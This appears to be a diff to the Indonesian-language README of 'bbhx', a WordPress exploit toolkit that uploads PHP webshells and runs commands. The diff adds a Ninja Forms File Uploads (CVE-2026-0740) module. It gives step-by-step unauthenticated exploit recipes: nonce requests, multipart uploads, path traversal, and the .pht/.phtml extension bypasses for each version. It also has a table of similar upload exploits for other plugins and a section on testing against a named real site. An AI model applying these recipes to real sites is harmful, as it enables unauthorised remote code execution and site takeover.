@@ -1,6 +1,6 @@
 # bbhx — WordPress Exploit Toolkit
 
-**Versi:** `2.2.0`
+**Versi:** `2.3.0`
 **Bahasa:** PHP 8.1+ (single file, CLI)
 **Dites di:** Windows + PHP 8.2.12, WordPress 7.2 (lab lokal)
 **Metode:** recon → cari vuln → unauth / brute / login → **dapetin webshell PHP** → eksekusi command
@@ -23,7 +23,21 @@ Yang diambil dari pendekatan `php2shell` cuma **metodenya** — pola umum recon 
 
 ## Versi
 
-### v2.2.0 (rilis terakhir) — modul Forminator (CVE-2026-15748)
+### v2.3.0 (rilis terakhir) — modul Ninja Forms File Uploads (CVE-2026-0740)
+
+- **Modul unauth baru** buat `ninja-forms-uploads` ≤ 3.3.26 (butuh plugin inti `ninja-forms` aktif; **gak butuh form / field upload beneran**):
+  - Step 1: `POST wp-admin/admin-ajax.php` `action=nf_fu_get_new_nonce&field_id=<16 digit random 1-9>` → di ≤ 3.3.26 nonce dibikinin buat field_id sembarang (tanpa cek field/form) → `{"success":true,"data":{"nonce":"...","nonce_expiry":...}}`.
+  - Step 2: `POST wp-admin/admin-ajax.php` multipart: `action=nf_fu_upload`, `nonce`, `form_id=<field_id>`, `field_id=<field_id>`, `image_jpg=<nama tujuan>` + file part `files-<field_id>` bernama **`image.jpg`** (tipe `image/jpeg`, isinya payload shell). Cek ekstensi cuma lihat nama `image.jpg` (lolos), lalu `_process()` lama pakai parameter POST `image_jpg` (slug dari nama file: `image.jpg` → `image_jpg`) mentah-mentah sebagai nama file tujuan `move_uploaded_file()`.
+  - Vektor per versi (`nfu_vectors()`):
+    - **≤ 3.3.24** — `image_jpg=../../../<shell>.php` → keluar dari `wp-content/uploads/ninja-forms/tmp/` ke `wp-content/<shell>.php` (traversal; jalan di Apache & nginx). Fallback `image_jpg=<shell>.php` → `wp-content/uploads/ninja-forms/tmp/<shell>.php`.
+    - **3.3.25** — `sanitize_file_name()` blokir traversal; blacklist cuma 7 ekstensi → coba `image_jpg=<shell>.phtml` (lalu `.pht`) di folder `tmp/`.
+    - **3.3.26** — blacklist 40 ekstensi (`.php`, `.phtml`, `.phar`, dll) tapi `.pht` belum masuk → coba `image_jpg=<shell>.pht` di `tmp/`.
+    - **≥ 3.3.27** (termasuk 3.3.37) — whitelist nama tujuan + `get_new_nonce()` validasi field; modul langsung warning "sudah ditambal" dan skip.
+  - Verifikasi: URL dicek `?bbhx=echo BBHX_OK`. Kalau file `.pht`/`.phtml` ke-upload tapi server gak map ekstensi itu ke PHP handler, tool bilang jujur "file ke-upload (HTTP 200) tapi TIDAK dieksekusi sbg PHP".
+- `vuln_db()` nambah `ninja-forms-uploads` max `3.3.26` (CVE-2026-0740); `probe_plugin_files()` nambah `file-uploads.php`; deteksi versi dari `Stable tag` di `readme.txt`.
+- `selftest` nambah cek: matching versi `ninja-forms-uploads` (3.3.26 kena; 3.3.27/3.3.37 aman), parser nonce `nfu_parse_nonce()` (JSON sukses / `success:false` / body `0`), dan `nfu_vectors()` per versi (3.3.24 traversal `.php`, 3.3.25 `.phtml`+`.pht`, 3.3.26 `.pht`, 3.3.27 kosong).
+
+### v2.2.0 — modul Forminator (CVE-2026-15748)
 
 - **Modul unauth baru** buat `forminator` ≤ 1.56.1:
   - Discovery: daftar halaman kandidat (REST `pages`/`posts`, fallback link homepage + sitemap) → parse form custom Forminator (`<form class="...forminator-custom-form..." data-form-id="...">`) → ambil `form_id`, `action`, `form_type`, `render_id`, `page_id`, `current_url`, `forminator_nonce`, field **Upload**, dan kandidat **carrier Select** (`select-N`).
@@ -245,7 +259,7 @@ php bbhx.php selftest
 4. **Acquire shell** (`acquire_shell()`), urutan strateginya:
    1. **Cache** — shell lama di state file masih hidup? pakai itu.
    2. **elFinder unauth (wp-file-manager ≤ 6.8, CVE-2020-25213)** — `cmd=open` ke `wp-content/plugins/wp-file-manager/lib/php/connector.minimal.php` buat dapet `cwd.hash` + `cwd.url`, lalu `cmd=upload` ke root volume (`lib/files/`). Fallback bikin subfolder `bbhx` via `cmd=mkdir`.
-   3. **Plugin unauth lain** (semua tanpa kredensial, dicoba kalau plugin terdeteksi): `simple-file-list` ≤ 4.2.2, `revslider` ≤ 3.0.95, `wp-symposium` ≤ 14.11, `pro-elements` / `elementor-pro` ≤ 4.2.1, `forminator` ≤ 1.56.1. Detail di [Modul unauth](#modul-unauth-tanpa-kredensial).
+   3. **Plugin unauth lain** (semua tanpa kredensial, dicoba kalau plugin terdeteksi): `simple-file-list` ≤ 4.2.2, `revslider` ≤ 3.0.95, `wp-symposium` ≤ 14.11, `pro-elements` / `elementor-pro` ≤ 4.2.1, `forminator` ≤ 1.56.1, `ninja-forms-uploads` ≤ 3.3.26. Detail di [Modul unauth](#modul-unauth-tanpa-kredensial).
    4. **Login**, lalu coba berurutan:
       - **REST media upload** — `POST /?rest_route=/wp/v2/media` + `X-WP-Nonce` (normalnya ditolak WP karena mime `.php` gak diizinkan; tetap dicoba kalau-kalau ada filter mime).
       - **Plugin zip upload** — zip plugin `bbhxshell` lewat `plugin-install.php?tab=upload` → `update.php?action=upload-plugin` → shell di `wp-content/plugins/bbhxshell/bbhxshell.php`.
@@ -269,6 +283,7 @@ Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **s
 | `pro-elements` | ≤ 4.2.1 | CVE-2026-32475 | `wp-admin/admin-ajax.php` → `action=elementor_pro_forms_send_form` + multipart `form_fields[<field>][0]` (file kosong) & `[1]` (payload) | `wp-content/uploads/elementor/forms/<uniqid>.php` |
 | `elementor-pro` | ≤ 4.2.1 | CVE-2026-32475 | sama kayak `pro-elements` (plugin Elementor Pro asli) | `wp-content/uploads/elementor/forms/<uniqid>.php` |
 | `forminator` | ≤ 1.56.1 | CVE-2026-15748 | `wp-admin/admin-ajax.php` → `action=forminator_submit_form_custom-forms`, forged record di field Select (`return=1`, `field_type=upload`, `field_array[additional-type]=ph(p)|text/x-php`) + upload payload | `wp-content/uploads/forminator/<form_id>_<wp_hash>/uploads/<random12>-<shell>.php` (URL dicari via REST media) |
+| `ninja-forms-uploads` | ≤ 3.3.26 | CVE-2026-0740 | `wp-admin/admin-ajax.php` → `action=nf_fu_get_new_nonce` (field_id random) lalu `action=nf_fu_upload` multipart file `image.jpg` + parameter `image_jpg=<nama tujuan>` | ≤ 3.3.24: `wp-content/<shell>.php` (traversal `../../../`); 3.3.25/3.3.26: `wp-content/uploads/ninja-forms/tmp/<shell>.phtml` / `.pht` |
 
 ### Catatan per modul
 
@@ -295,7 +310,19 @@ Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **s
   - **Nama file & URL**: nama file = `<12 karakter random>-<shell>.php` di `wp-content/uploads/forminator/<form_id>_<wp_hash(form_id)>/uploads/` — gak bisa ditebak. Karena `use_library=1`, Forminator bikin attachment (`wp_insert_attachment`), jadi URL dicari lewat REST media (`/wp-json/wp/v2/media?search=<basename>` atau `/?rest_route=/wp/v2/media&search=<basename>`), lalu diverifikasi `?bbhx=echo BBHX_OK`. Kalau REST media diblok atau form pakai field payment (upload masuk folder tmp, bukan attachment), modul jujur bilang file gak ketemu.
   - **Catatan eksekusi**: Forminator nulis `.htaccess` di `wp-content/uploads/forminator/` yang mematikan eksekusi PHP di **Apache** (`SetHandler none`, `php_flag engine off`). Di lab `php -S` `.htaccess` diabaikan jadi shell jalan; di Apache/nginx yang deny PHP di uploads modul bakal lapor "file ketemu di media tapi tidak dieksekusi sbg PHP" — itu perilaku server, bukan bug tool.
   - **Versi**: `readme.txt` Forminator punya `Stable tag` basi (1.56.1 zip nulis `1.56.0`), jadi enum pakai heading changelog pertama (`= 1.56.1 (...)`) buat slug ini.
-- **Deteksi versi** — `simple-file-list`, `wp-symposium`, `wp-file-manager`, `elementor-pro`, `forminator` (khusus Forminator: changelog pertama di `readme.txt`) dari `readme.txt`; `pro-elements` `readme.txt`-nya 0 byte → versi diambil dari `changelog.txt` (heading pertama: `#### 4.1.0 - 2026-05-26`); `revslider` premium gak punya `readme.txt` → `release_log.txt` atau header `revslider.php`. File penanda non-`readme.txt`: `probe_plugin_statics()` (statis) & `probe_plugin_files()` (file utama `.php`, cuma dihitung kalau code 200 — di server nginx yg deny `.php` di `wp-content`, file penanda `.php` balas 403 dan **tidak** dihitung biar gak false positive).
+- **ninja-forms-uploads (CVE-2026-0740)** — modul unauth untuk Ninja Forms File Uploads ≤ 3.3.26:
+  - **Syarat target**: plugin inti **Ninja Forms** + add-on **Ninja Forms File Uploads** aktif, versi add-on ≤ 3.3.26. **Gak butuh form/field upload yang ada** — `field_id` cukup 16 digit random (`1-9`) dan `nf_fu_get_new_nonce` di versi rentan gak ngecek field/form.
+  - **Yang dikirim**: (1) `POST /wp-admin/admin-ajax.php` `action=nf_fu_get_new_nonce&field_id=<fid>` → ambil `data.nonce`; (2) multipart `action=nf_fu_upload`, `nonce`, `form_id=<fid>`, `field_id=<fid>`, `image_jpg=<dest>`, file `files-<fid>` dengan **filename `image.jpg`** + MIME `image/jpeg` (isi = shell PHP).
+  - **Kenapa lolos**: validasi ekstensi cuma lihat nama asli `image.jpg` (lolos whitelist/blacklist). Setelah itu `_process()` versi lama nyari parameter POST dari slug nama file (`image.jpg` → `image_jpg`) dan langsung pakai nilainya sebagai nama file tujuan `move_uploaded_file()` tanpa sanitasi.
+  - **Vektor per versi**:
+    - **≤ 3.3.24**: `image_jpg=../../../<shell>.php` → `get_path()` nempelin nama ke `wp-content/uploads/ninja-forms/tmp/` tanpa sanitasi → file mendarat di `wp-content/<shell>.php`. Fallback `image_jpg=<shell>.php` → `tmp/<shell>.php` (di Apache klasik `.htaccess` tmp cuma ngatur header, `mod_php`/php-fpm tetep eksekusi `.php`; di nginx tmp biasanya 403).
+    - **3.3.25**: `sanitize_file_name()` matiin traversal; blacklist cuma 7 ekstensi → `.phtml` (lalu `.pht`) masih lolos di `tmp/`.
+    - **3.3.26**: blacklist 40 ekstensi (termasuk `.php`, `.phtml`, `.phar`, `.php3`–`.php8`), tapi **`.pht` belum diblok** → `image_jpg=<shell>.pht` di `tmp/`.
+    - **≥ 3.3.27**: nama tujuan divalidasi whitelist + `get_new_nonce()` ngecek field beneran ada; modul langsung warning "sudah ditambal" dan skip (kalau versi gak kebaca, nonce request bakal dibales `success:false` → modul lapor gagal).
+  - **Eksekusi `.pht`/`.phtml`**: cuma jalan kalau web server map ekstensi itu ke PHP handler (Apache umumnya `AddType application/x-httpd-php .pht .phtml`; nginx/php-fpm biasanya cuma `.php`). Kalau file ke-upload tapi gak dieksekusi, modul lapor jelas + URL file-nya, bukan ngaku sukses.
+  - **Catatan `.htaccess` tmp**: plugin nulis `wp-content/uploads/ninja-forms/tmp/.htaccess` (`ForceType application/octet-stream`, `Content-Disposition: attachment`, `FilesMatch` image). Itu **bukan** pemblokir eksekusi PHP — cuma header; `mod_php`/php-fpm tetep jalanin `.php`/`.pht` sesuai handler server. Di `php -S` `.htaccess` diabaikan.
+  - **Versi**: deteksi dari `Stable tag` di `readme.txt` (3.3.37 readme nulis `Stable tag: 3.3.37`); alternatif dari blog Lexfo: `nfpluginsettings.js?ver=<versi>` yang ke-load di homepage.
+- **Deteksi versi** — `simple-file-list`, `wp-symposium`, `wp-file-manager`, `elementor-pro`, `forminator` (khusus Forminator: changelog pertama di `readme.txt`), `ninja-forms-uploads` dari `readme.txt`; `pro-elements` `readme.txt`-nya 0 byte → versi diambil dari `changelog.txt` (heading pertama: `#### 4.1.0 - 2026-05-26`); `revslider` premium gak punya `readme.txt` → `release_log.txt` atau header `revslider.php`. File penanda non-`readme.txt`: `probe_plugin_statics()` (statis) & `probe_plugin_files()` (file utama `.php`, cuma dihitung kalau code 200 — di server nginx yg deny `.php` di `wp-content`, file penanda `.php` balas 403 dan **tidak** dihitung biar gak false positive).
 
 ### Hasil tes lab lokal
 
@@ -311,6 +338,9 @@ Lab: WordPress 7.2 + SQLite, PHP 8.2.12, `php -S 127.0.0.1:8080`. Semua tes **ta
 | `pro-elements` | 4.4.2 (aktif, patched) | zip proelements.org | `vuln` gak hit; `shell` → peringatan "sudah ditambal" + saran kredensial (gak crash); `shell --pe-alt` → `.php8` ke-upload tapi **gak dieksekusi** `php -S` → output jujur "file ketemu TAPI tidak dieksekusi sebagai PHP" |
 | `forminator` | 1.56.1 (aktif) | zip Forminator (wp.org) | `vuln` hit CVE-2026-15748; `shell` **tanpa `-U/-P`** → `[forminator (CVE-2026-15748 forged upload)]`, URL ketemu via REST media, `cmd` jalan; dites di 2 form lab: form biasa (Upload + Select) & form dgn **text/email/upload/select required** (dummy + PNG valid lolos) |
 | `forminator` | 1.56.2 (aktif, patched) | zip Forminator (wp.org) | enum baca versi 1.56.2 dari changelog; `shell` → warning "sudah ditambal" + skip, gak ada file ke-upload |
+| `ninja-forms-uploads` | 3.3.24 (emulasi lab dari 3.3.37) | plugin asli 3.3.37 (premium, gak ada di wp.org) + patch lab balik ke logika rentan ≤ 3.3.24 | `vuln` hit CVE-2026-0740; `shell` **tanpa `-U/-P`** → `[ninja-forms-uploads (CVE-2026-0740 temp-name traversal)]`, file mendarat di `wp-content/bbhx.php`, `cmd` → `BBHX_CMD_OK`; `cmd` jalan |
+| `ninja-forms-uploads` | 3.3.26 (emulasi lab dari 3.3.37) | plugin asli 3.3.37 + patch lab (sanitize + blacklist 40 ekstensi, tanpa whitelist) | `shell` → coba `.pht` di `tmp/bbhx.pht`; `php -S` **gak eksekusi `.pht`** → output jujur "file ke-upload (HTTP 200) tapi TIDAK dieksekusi sbg PHP", gak ngaku sukses |
+| `ninja-forms-uploads` | 3.3.37 (asli patched, aktif) | plugin asli 3.3.37 | `shell` → warning "sudah ditambal" + skip, gak ada request upload |
 
 Catatan jujur soal tes:
 
@@ -318,6 +348,7 @@ Catatan jujur soal tes:
 - `simple-file-manager ≤ 2.4.1` **tidak dipakai** karena gak ada bukti vuln-nya (plugin aslinya cuma viewer/editor sampai 1.3.1 dan udah ditutup 2022).
 - `pro-elements` di lab = plugin asli dari zip `proelements.org` (4.1.0 & 4.4.2), gak disuntik patch.
 - `forminator` di lab = plugin asli dari zip (1.56.1 & 1.56.2), gak disuntik patch. Form lab dibikin lewat `wp-cli eval-file` (form custom + halaman shortcode `[forminator_form id="..."]`); versi 1.56.1 zip nulis `Stable tag: 1.56.0` di readme tapi changelog teratas `= 1.56.1`, jadi enum ambil changelog. Eksekusi shell di lab jalan karena `php -S` abaikan `.htaccess` Forminator; di Apache `.htaccess` itu bakal matiin PHP di folder uploads (lihat catatan modul).
+- `ninja-forms-uploads` itu plugin premium (gak ada di downloads.wordpress.org; zip 3.3.24/3.3.26 gak tersedia gratis). Di lab dipakai **plugin asli 3.3.37** (ninja-forms inti 3.16.4) yang `get_new_nonce()`, `_validate()`, dan `_process()`-nya dipatch di lab balik ke logika rentan sesuai blog Lexfo/Ambionics: varian **3.3.24** (temp-name mentah + traversal, tanpa cek konten/ekstensi tujuan) dan varian **3.3.26** (`sanitize_file_name` + blacklist 40 ekstensi, tanpa whitelist), plus `Stable tag` readme disamain biar enum baca versi yang diemulasi. Jadi **bukan zip 3.3.24/3.3.26 asli** — yang dites adalah alur exploit terhadap logika rentan yang direkonstruksi dari blog; versi 3.3.37 asli dites terpisah dan beneran nolak (warning "sudah ditambal"). Vektor `.phtml` (3.3.25) belum dites lab terpisah, cuma ikut tabel blog. Di `php -S`, `.pht` gak dieksekusi (cuma `.php`), jadi tes 3.3.26 berhenti di "file ke-upload tapi tidak dieksekusi" — itu memang perilaku yang diharapkan dari laporan jujur tool.
 
 ### Hasil tes target asli (usbypkp.ac.id)
 
@@ -350,7 +381,7 @@ Bukan lab — target beneran yang lo punya (nggak diubah apa-apa, cuma baca + su
 
 ```json
 {
-  "tool": { "name": "bbhx", "version": "2.2.0" },
+  "tool": { "name": "bbhx", "version": "2.3.0" },
   "target": "http://127.0.0.1:8080",
   "shell": {
     "url": "http://127.0.0.1:8080/wp-content/uploads/elementor/forms/6b35102e27264.php",
@@ -430,6 +461,7 @@ rm -f /tmp/bbhx_*
   - `wp-content/plugins/wp-symposium/server/php/bbhx*/` (atau `<docroot>/bbhx*/` kalau shell mendarat di root web)
   - `wp-content/uploads/elementor/forms/*.php` (hasil exploit PRO Elements / Elementor Pro; folder + `index.php`/`.htaccess`-nya biarin aja kalau formnya masih dipakai)
   - `wp-content/uploads/forminator/<form_id>_<hash>/uploads/*.php` + file dummy `*.png` (hasil exploit Forminator; di WordPress asli file ini juga muncul sebagai attachment Media, hapus lewat Media Library / `wp post delete <id> --force` biar bersih)
+  - `wp-content/<shell>.php` (hasil traversal Ninja Forms File Uploads ≤ 3.3.24) atau `wp-content/uploads/ninja-forms/tmp/<shell>.pht` / `.phtml` / `.php` + folder `wp-content/uploads/ninja-forms/` (hasil NFU ≤ 3.3.26; kalau folder tmp gak dipakai form lain, hapus aja sekalian, tapi `.htaccess`-nya dibikin ulang plugin kalo upload lagi)
 - Hapus state/cookie lokal: `Remove-Item "$env:TEMP\bbhx_*" -Force`.
 
 ---
@@ -449,7 +481,7 @@ DB bawaan ada di fungsi `vuln_db()` dalam `bbhx.php` — formatnya array:
 
 Entri cocok kalau versi terdeteksi `<= max` (`version_compare`). Daftar plugin yang di-probe (selain yang kelihatan di HTML) ada di `probe_plugin_slugs()`; file penanda plugin ada di `probe_plugin_statics()` (statis: readme / changelog / license / release_log) dan `probe_plugin_files()` (file utama `.php`, cuma dihitung kalau code 200).
 
-Isi bawaan **v2.2.0**:
+Isi bawaan **v2.3.0**:
 
 | Target | Versi rentan | CVE | Keterangan |
 |---|---|---|---|
@@ -461,6 +493,7 @@ Isi bawaan **v2.2.0**:
 | `pro-elements` | ≤ 4.2.1 | CVE-2026-32475 | Elementor Form File Upload: file kosong di index 0 bikin validasi `return` → upload `.php` unauth |
 | `elementor-pro` | ≤ 4.2.1 | CVE-2026-32475 | sama (plugin Elementor Pro asli) |
 | `forminator` | ≤ 1.56.1 | CVE-2026-15748 | Forminator custom form: forged Select record → upload `.php` unauth |
+| `ninja-forms-uploads` | ≤ 3.3.26 | CVE-2026-0740 | Ninja Forms File Uploads: POST temp-name (`image_jpg`) dipakai mentah → traversal `.php` (≤ 3.3.24) / `.pht` di tmp (≤ 3.3.26) unauth |
 
 ---
 
@@ -483,3 +516,4 @@ bbhx/
 - CVE-2017-5487 — WordPress ≤ 4.7.1 REST API content injection
 - CVE-2026-32475 — Elementor Pro / PRO Elements ≤ 4.2.1 `modules/forms/fields/upload.php` `validation()` pakai `return` (bukan `continue`) saat field upload non-required ketemu file kosong (`UPLOAD_ERR_NO_FILE`) → file payload berikutnya lolos validasi; PoC/Nuclei: `CVE-2026-32475.yaml`, Patchstack (timing brute-force nama file), Wordfence
 - CVE-2026-15748 — Forminator ≤ 1.56.1 custom form: forged Select record (`return=1`, `field_type=upload`, `field_array[additional-type]=ph(p)|text/x-php`) → unauth upload `.php` (fixed 1.56.2)
+- CVE-2026-0740 — Ninja Forms File Uploads ≤ 3.3.26: parameter POST `image_jpg` (slug nama file `image.jpg`) dipakai mentah sbg nama file tujuan `move_uploaded_file()` → traversal `.php` (≤ 3.3.24), `.phtml`/`.pht` di `uploads/ninja-forms/tmp/` (3.3.25/3.3.26); fixed 3.3.27; blog Lexfo/Ambionics `blog.lexfo.fr/ninja-forms-uploads_rce.html`, GHSA-v8wq-rjpf-669f
